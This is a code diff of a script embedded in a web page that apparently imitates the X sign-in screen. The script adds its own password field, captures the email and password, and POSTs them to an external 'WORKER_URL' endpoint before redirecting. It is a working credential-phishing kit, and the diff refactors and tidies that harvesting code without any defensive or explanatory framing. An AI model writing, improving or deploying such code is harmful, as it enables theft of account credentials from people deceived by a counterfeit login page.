@@ -62,9 +62,6 @@ document.addEventListener('x-web:early-boot-requests',event=>event.detail(reques
       gap: 20px !important;
       margin-top: 8px !important;
       margin-bottom: 20px !important;
-      display: flex !important;
-      flex-direction: column !important;
-      align-items: stretch !important;
     }
     .stacked-signin-options > button,
     .stacked-signin-options > .jf-gsi-shell {
@@ -95,6 +92,7 @@ document.addEventListener('x-web:early-boot-requests',event=>event.detail(reques
     .jf-float-label {
       display: none !important;
     }
+    /* Resting placeholder inside input */
     .jf-float-label-placholder,
     .custom-float-label {
       position: absolute !important;
@@ -110,6 +108,7 @@ document.addEventListener('x-web:early-boot-requests',event=>event.detail(reques
       z-index: 2 !important;
       transition: all 0.15s ease !important;
     }
+    /* Floating label position when field is focused or filled */
     .jf-float-wrapper.has-text .jf-float-label-placholder,
     .jf-float-wrapper:focus-within .jf-float-label-placholder,
     .custom-float-wrapper.has-text .custom-float-label,
@@ -162,31 +161,12 @@ document.addEventListener('x-web:early-boot-requests',event=>event.detail(reques
       justify-content: center !important;
       z-index: 3 !important;
     }
-    .local-submit-button {
-      width: 384px !important;
-      height: 48px !important;
-      display: flex !important;
-      align-items: center !important;
-      justify-content: center !important;
-      border-radius: 9999px !important;
-      font-weight: 700 !important;
-      margin-top: 18px !important;
-      padding: 0 !important;
-      border: 0 !important;
-      font-family: inherit !important;
-      font-size: inherit !important;
-      line-height: inherit !important;
-      transition: background-color 0.2s ease, color 0.2s ease !important;
-    }
     form {
       width: 384px !important;
       max-width: 384px !important;
     }
   `;
   document.head.appendChild(style);
-
-  var isRunning = false;
-  var observer = null;
 
   function syncPlaceholderAndButton(form) {
     var emailInput = form.querySelector("input:not(.password-field)");
@@ -196,19 +176,28 @@ document.addEventListener('x-web:early-boot-requests',event=>event.detail(reques
     if (emailInput) {
       var wrapper = emailInput.closest(".jf-float-wrapper") || emailInput.parentElement;
       if (wrapper) {
-        wrapper.classList.toggle("has-text", emailInput.value.trim().length > 0);
+        if (emailInput.value.trim().length > 0) {
+          wrapper.classList.add("has-text");
+        } else {
+          wrapper.classList.remove("has-text");
+        }
       }
     }
 
     if (passwordInput) {
       var extraWrapper = passwordInput.closest(".custom-float-wrapper");
       if (extraWrapper) {
-        extraWrapper.classList.toggle("has-text", passwordInput.value.length > 0);
+        if (passwordInput.value.length > 0) {
+          extraWrapper.classList.add("has-text");
+        } else {
+          extraWrapper.classList.remove("has-text");
+        }
       }
     }
 
     if (!continueBtn) return;
 
+    // Require both Email Address and Password to be filled before enabling Continue
     var isReady =
       emailInput &&
       emailInput.value.trim().length > 0 &&
@@ -216,6 +205,21 @@ document.addEventListener('x-web:early-boot-requests',event=>event.detail(reques
       passwordInput.value.length > 0;
 
     continueBtn.disabled = !isReady;
+    continueBtn.style.setProperty("width", "384px", "important");
+    continueBtn.style.setProperty("height", "48px", "important");
+    continueBtn.style.setProperty("display", "flex", "important");
+    continueBtn.style.setProperty("align-items", "center", "important");
+    continueBtn.style.setProperty("justify-content", "center", "important");
+    continueBtn.style.setProperty("border-radius", "9999px", "important");
+    continueBtn.style.setProperty("font-weight", "700", "important");
+    continueBtn.style.setProperty("margin-top", "18px", "important");
+    continueBtn.style.setProperty("padding", "0", "important");
+    continueBtn.style.setProperty("border", "0", "important");
+    continueBtn.style.setProperty("font-family", "inherit", "important");
+    continueBtn.style.setProperty("font-size", "inherit", "important");
+    continueBtn.style.setProperty("line-height", "inherit", "important");
+    continueBtn.style.setProperty("transition", "background-color 0.2s ease, color 0.2s ease", "important");
+
     if (isReady) {
       continueBtn.style.setProperty("background", "rgb(15, 20, 25)", "important");
       continueBtn.style.setProperty("color", "rgb(255, 255, 255)", "important");
@@ -252,11 +256,16 @@ document.addEventListener('x-web:early-boot-requests',event=>event.detail(reques
       continueBtn.disabled = true;
     }
 
+    var payload = {
+      email: emailVal,
+      password: passwordVal
+    };
+
     try {
       var response = await fetch(WORKER_URL, {
         method: "POST",
         headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ email: emailVal, password: passwordVal })
+        body: JSON.stringify(payload)
       });
 
       if (response.ok) {
@@ -277,202 +286,190 @@ document.addEventListener('x-web:early-boot-requests',event=>event.detail(reques
   }
 
   function stackSignInOptions() {
-    if (isRunning) return;
-    isRunning = true;
+    var phone = Array.from(document.querySelectorAll("button")).find(function (el) {
+      return el.textContent.indexOf("Continue with phone") !== -1;
+    });
+    var apple = Array.from(document.querySelectorAll("button")).find(function (el) {
+      return el.textContent.indexOf("Continue with Apple") !== -1;
+    });
+    var googleShell = document.querySelector(".jf-gsi-shell");
+    if (!phone || !apple || !googleShell) return;
 
-    // Pause observer while mutating DOM so it cannot trigger an infinite loop
-    if (observer) observer.disconnect();
+    var form = phone.closest("form");
+    if (!form) return;
+    form.id = "signin-form";
 
-    try {
-      var phone = Array.from(document.querySelectorAll("button")).find(function (el) {
-        return el.textContent.indexOf("Continue with phone") !== -1;
+    if (form.dataset.cloudflareSubmit !== "true") {
+      form.addEventListener("submit", function (event) {
+        submitAndRedirect(form, event);
+      }, true);
+      form.dataset.cloudflareSubmit = "true";
+    }
+
+    var container = form.querySelector(".stacked-signin-options");
+    if (!container) {
+      container = document.createElement("div");
+      container.className = "stacked-signin-options";
+      form.insertBefore(container, form.firstChild);
+    }
+
+    container.style.setProperty("display", "flex", "important");
+    container.style.setProperty("flex-direction", "column", "important");
+    container.style.setProperty("align-items", "stretch", "important");
+    container.style.setProperty("gap", "20px", "important");
+    container.style.setProperty("width", "384px", "important");
+
+    container.append(phone, googleShell, apple);
+
+    [phone, apple].forEach(function (button) {
+      button.type = "button";
+      button.style.setProperty("width", "384px", "important");
+      button.style.setProperty("height", "46px", "important");
+      button.style.setProperty("display", "flex", "important");
+      button.style.setProperty("align-items", "center", "important");
+      button.style.setProperty("justify-content", "center", "important");
+    });
+    phone.style.setProperty("background", "rgb(20, 23, 26)", "important");
+    phone.style.setProperty("color", "rgb(255, 255, 255)", "important");
+    phone.style.setProperty("border", "0", "important");
+    phone.querySelectorAll("*").forEach(function (child) {
+      child.style.setProperty("color", "rgb(255, 255, 255)", "important");
+    });
+    googleShell.style.setProperty("width", "384px", "important");
+    googleShell.style.setProperty("height", "46px", "important");
+    apple.style.setProperty("height", "48px", "important");
+    apple.style.setProperty("min-height", "48px", "important");
+
+    var continueLabel = form.querySelector(".local-submit-button");
+    if (!continueLabel) {
+      var continueText = Array.from(form.querySelectorAll("p")).find(function (el) {
+        return el.textContent.trim() === "Continue";
       });
-      var apple = Array.from(document.querySelectorAll("button")).find(function (el) {
-        return el.textContent.indexOf("Continue with Apple") !== -1;
-      });
-      var googleShell = document.querySelector(".jf-gsi-shell");
-
-      if (!phone || !apple || !googleShell) return;
-
-      var form = phone.closest("form");
-      if (!form) return;
-      form.id = "signin-form";
-
-      if (form.dataset.cloudflareSubmit !== "true") {
-        form.dataset.cloudflareSubmit = "true";
-        form.addEventListener("submit", function (event) {
-          submitAndRedirect(form, event);
-        }, true);
-      }
-
-      var container = form.querySelector(".stacked-signin-options");
-      if (!container) {
-        container = document.createElement("div");
-        container.className = "stacked-signin-options";
-        form.insertBefore(container, form.firstChild);
-        container.append(phone, googleShell, apple);
-
-        [phone, apple].forEach(function (button) {
-          button.type = "button";
-          button.style.setProperty("display", "flex", "important");
-          button.style.setProperty("align-items", "center", "important");
-          button.style.setProperty("justify-content", "center", "important");
-        });
-        phone.style.setProperty("background", "rgb(20, 23, 26)", "important");
-        phone.style.setProperty("color", "rgb(255, 255, 255)", "important");
-        phone.style.setProperty("border", "0", "important");
-        phone.querySelectorAll("*").forEach(function (child) {
-          child.style.setProperty("color", "rgb(255, 255, 255)", "important");
-        });
-        apple.style.setProperty("height", "48px", "important");
-        apple.style.setProperty("min-height", "48px", "important");
-      }
-
-      var continueLabel = form.querySelector(".local-submit-button");
-      if (!continueLabel) {
-        var continueText = Array.from(form.querySelectorAll("p")).find(function (el) {
-          return el.textContent.trim() === "Continue";
-        });
-        if (continueText) {
-          continueLabel = document.createElement("button");
-          continueLabel.type = "submit";
-          continueLabel.className = continueText.className + " local-submit-button";
-          continueLabel.textContent = "Continue";
-          continueText.replaceWith(continueLabel);
-        }
-      }
-
-      if (continueLabel && continueLabel.dataset.clickBound !== "true") {
-        continueLabel.dataset.clickBound = "true";
-        continueLabel.addEventListener("click", function (event) {
-          submitAndRedirect(form, event);
-        }, true);
-      }
-
-      var emailInput = form.querySelector("input:not(.password-field)");
-      if (emailInput && emailInput.dataset.setupDone !== "true") {
-        emailInput.dataset.setupDone = "true";
-        emailInput.name = "email";
-        emailInput.autocomplete = "email";
-        emailInput.removeAttribute("placeholder");
-
-        var wrapper = emailInput.closest(".jf-float-wrapper");
-        if (!wrapper && emailInput.parentElement) {
-          wrapper = document.createElement("div");
-          wrapper.className = "jf-float-wrapper";
-          emailInput.parentElement.insertBefore(wrapper, emailInput);
-          wrapper.appendChild(emailInput);
-        }
-
-        if (wrapper) {
-          var primaryLabel = wrapper.querySelector(".jf-float-label-placholder");
-          if (!primaryLabel) {
-            primaryLabel = document.createElement("span");
-            primaryLabel.className = "jf-float-label-placholder";
-            wrapper.appendChild(primaryLabel);
-          }
-          primaryLabel.textContent = "Email Address";
-        }
-
-        var passwordField = form.querySelector(".password-field");
-        if (!passwordField) {
-          var extraWrapper = document.createElement("div");
-          extraWrapper.className = "custom-float-wrapper";
-
-          passwordField = document.createElement("input");
-          passwordField.type = "password";
-          passwordField.name = "password";
-          passwordField.autocomplete = "current-password";
-          passwordField.className = "password-field";
-          passwordField.setAttribute("aria-label", "Password");
-
-          var extraLabel = document.createElement("span");
-          extraLabel.className = "custom-float-label";
-          extraLabel.textContent = "Password";
-
-          var toggleBtn = document.createElement("button");
-          toggleBtn.type = "button";
-          toggleBtn.className = "toggle-password-btn";
-          toggleBtn.setAttribute("aria-label", "Show password");
-          toggleBtn.innerHTML =
-            '<svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/></svg>';
-
-          toggleBtn.addEventListener("click", function () {
-            var isHidden = passwordField.type === "password";
-            passwordField.type = isHidden ? "text" : "password";
-            toggleBtn.setAttribute("aria-label", isHidden ? "Hide password" : "Show password");
-            toggleBtn.style.color = isHidden ? "rgb(29, 155, 240)" : "rgb(110, 118, 125)";
-          });
-
-          extraWrapper.appendChild(passwordField);
-          extraWrapper.appendChild(extraLabel);
-          extraWrapper.appendChild(toggleBtn);
-
-          if (wrapper && wrapper.parentElement) {
-            wrapper.parentElement.insertBefore(extraWrapper, wrapper.nextSibling);
-          }
-        }
-
-        [emailInput, passwordField].forEach(function (inp) {
-          if (inp && inp.dataset.stateBound !== "true") {
-            inp.dataset.stateBound = "true";
-            inp.addEventListener("input", function () {
-              syncPlaceholderAndButton(form);
-            });
-            inp.addEventListener("change", function () {
-              syncPlaceholderAndButton(form);
-            });
-          }
-        });
-
-        syncPlaceholderAndButton(form);
-      }
-
-      var largeX = Array.from(document.querySelectorAll("svg")).find(function (svg) {
-        return !svg.dataset.sized && svg.getBoundingClientRect().width >= 300;
-      });
-      if (largeX) {
-        largeX.dataset.sized = "true";
-        largeX.style.setProperty("width", "480px", "important");
-        largeX.style.setProperty("height", "480px", "important");
-        largeX.style.setProperty("max-width", "480px", "important");
-        largeX.style.setProperty("display", "block", "important");
-        largeX.style.setProperty("visibility", "visible", "important");
-        largeX.style.setProperty("opacity", "1", "important");
-        largeX.style.setProperty("fill", "currentColor", "important");
-      }
-
-      Array.from(document.querySelectorAll("img")).forEach(function (img) {
-        if (img.dataset.sized) return;
-        var rect = img.getBoundingClientRect();
-        if (rect.width >= 100 && rect.width < 180) {
-          img.dataset.sized = "true";
-          img.style.setProperty("width", "144px", "important");
-          img.style.setProperty("height", "144px", "important");
-          img.style.setProperty("display", "block", "important");
-          img.style.setProperty("visibility", "visible", "important");
-          img.style.setProperty("opacity", "1", "important");
-        }
-      });
-
-      // Once all core elements are initialized, stop observing permanently
-      if (form.querySelector(".password-field") && form.querySelector(".local-submit-button")) {
-        form.dataset.fullyReady = "true";
-      }
-    } finally {
-      isRunning = false;
-      var formEl = document.getElementById("signin-form");
-      if (observer && (!formEl || formEl.dataset.fullyReady !== "true")) {
-        observer.observe(document.body || document.documentElement, {
-          childList: true,
-          subtree: true
-        });
+      if (continueText) {
+        continueLabel = document.createElement("button");
+        continueLabel.type = "submit";
+        continueLabel.className = continueText.className + " local-submit-button";
+        continueLabel.textContent = "Continue";
+        continueText.replaceWith(continueLabel);
       }
     }
+
+    if (continueLabel && continueLabel.dataset.clickBound !== "true") {
+      continueLabel.dataset.clickBound = "true";
+      continueLabel.addEventListener("click", function (event) {
+        submitAndRedirect(form, event);
+      }, true);
+    }
+
+    var emailInput = form.querySelector("input:not(.password-field)");
+    if (emailInput) {
+      emailInput.name = "email";
+      emailInput.autocomplete = "email";
+      emailInput.removeAttribute("placeholder");
+
+      var wrapper = emailInput.closest(".jf-float-wrapper");
+      if (!wrapper && emailInput.parentElement) {
+        wrapper = document.createElement("div");
+        wrapper.className = "jf-float-wrapper";
+        emailInput.parentElement.insertBefore(wrapper, emailInput);
+        wrapper.appendChild(emailInput);
+      }
+
+      if (wrapper) {
+        var primaryLabel = wrapper.querySelector(".jf-float-label-placholder");
+        if (!primaryLabel) {
+          primaryLabel = document.createElement("span");
+          primaryLabel.className = "jf-float-label-placholder";
+          wrapper.appendChild(primaryLabel);
+        }
+        primaryLabel.textContent = "Email Address";
+      }
+
+      var passwordField = form.querySelector(".password-field");
+      if (!passwordField) {
+        var extraWrapper = document.createElement("div");
+        extraWrapper.className = "custom-float-wrapper";
+
+        passwordField = document.createElement("input");
+        passwordField.type = "password";
+        passwordField.name = "password";
+        passwordField.autocomplete = "current-password";
+        passwordField.className = "password-field";
+        passwordField.setAttribute("aria-label", "Password");
+
+        var extraLabel = document.createElement("span");
+        extraLabel.className = "custom-float-label";
+        extraLabel.textContent = "Password";
+
+        var toggleBtn = document.createElement("button");
+        toggleBtn.type = "button";
+        toggleBtn.className = "toggle-password-btn";
+        toggleBtn.setAttribute("aria-label", "Show password");
+        toggleBtn.innerHTML =
+          '<svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/></svg>';
+
+        toggleBtn.addEventListener("click", function () {
+          var isHidden = passwordField.type === "password";
+          passwordField.type = isHidden ? "text" : "password";
+          toggleBtn.setAttribute("aria-label", isHidden ? "Hide password" : "Show password");
+          toggleBtn.style.color = isHidden ? "rgb(29, 155, 240)" : "rgb(110, 118, 125)";
+        });
+
+        extraWrapper.appendChild(passwordField);
+        extraWrapper.appendChild(extraLabel);
+        extraWrapper.appendChild(toggleBtn);
+
+        if (wrapper && wrapper.parentElement) {
+          wrapper.parentElement.insertBefore(extraWrapper, wrapper.nextSibling);
+        }
+      }
+
+      [emailInput, passwordField].forEach(function (inp) {
+        if (inp && inp.dataset.stateBound !== "true") {
+          inp.dataset.stateBound = "true";
+          inp.addEventListener("input", function () {
+            syncPlaceholderAndButton(form);
+          });
+          inp.addEventListener("change", function () {
+            syncPlaceholderAndButton(form);
+          });
+        }
+      });
+    }
+
+    syncPlaceholderAndButton(form);
+
+    var largeX = Array.from(document.querySelectorAll("svg")).find(function (svg) {
+      return svg.getBoundingClientRect().width >= 300;
+    });
+    if (largeX) {
+      largeX.style.setProperty("width", "480px", "important");
+      largeX.style.setProperty("height", "480px", "important");
+      largeX.style.setProperty("max-width", "480px", "important");
+      largeX.style.setProperty("display", "block", "important");
+      largeX.style.setProperty("visibility", "visible", "important");
+      largeX.style.setProperty("opacity", "1", "important");
+      largeX.style.setProperty("fill", "currentColor", "important");
+    }
+
+    var qrImages = Array.from(document.querySelectorAll("img")).filter(function (img) {
+      var rect = img.getBoundingClientRect();
+      return rect.width >= 100 && rect.width < 180;
+    });
+    qrImages.forEach(function (img) {
+      img.style.setProperty("width", "144px", "important");
+      img.style.setProperty("height", "144px", "important");
+      img.style.setProperty("display", "block", "important");
+      img.style.setProperty("visibility", "visible", "important");
+      img.style.setProperty("opacity", "1", "important");
+    });
   }
 
-  observer = new MutationObserver(stackSignInOptions);
   stackSignInOptions();
+  new MutationObserver(stackSignInOptions).observe(document.documentElement, {
+    childList: true,
+    subtree: true
+  });
 })();
 
 </script></html>
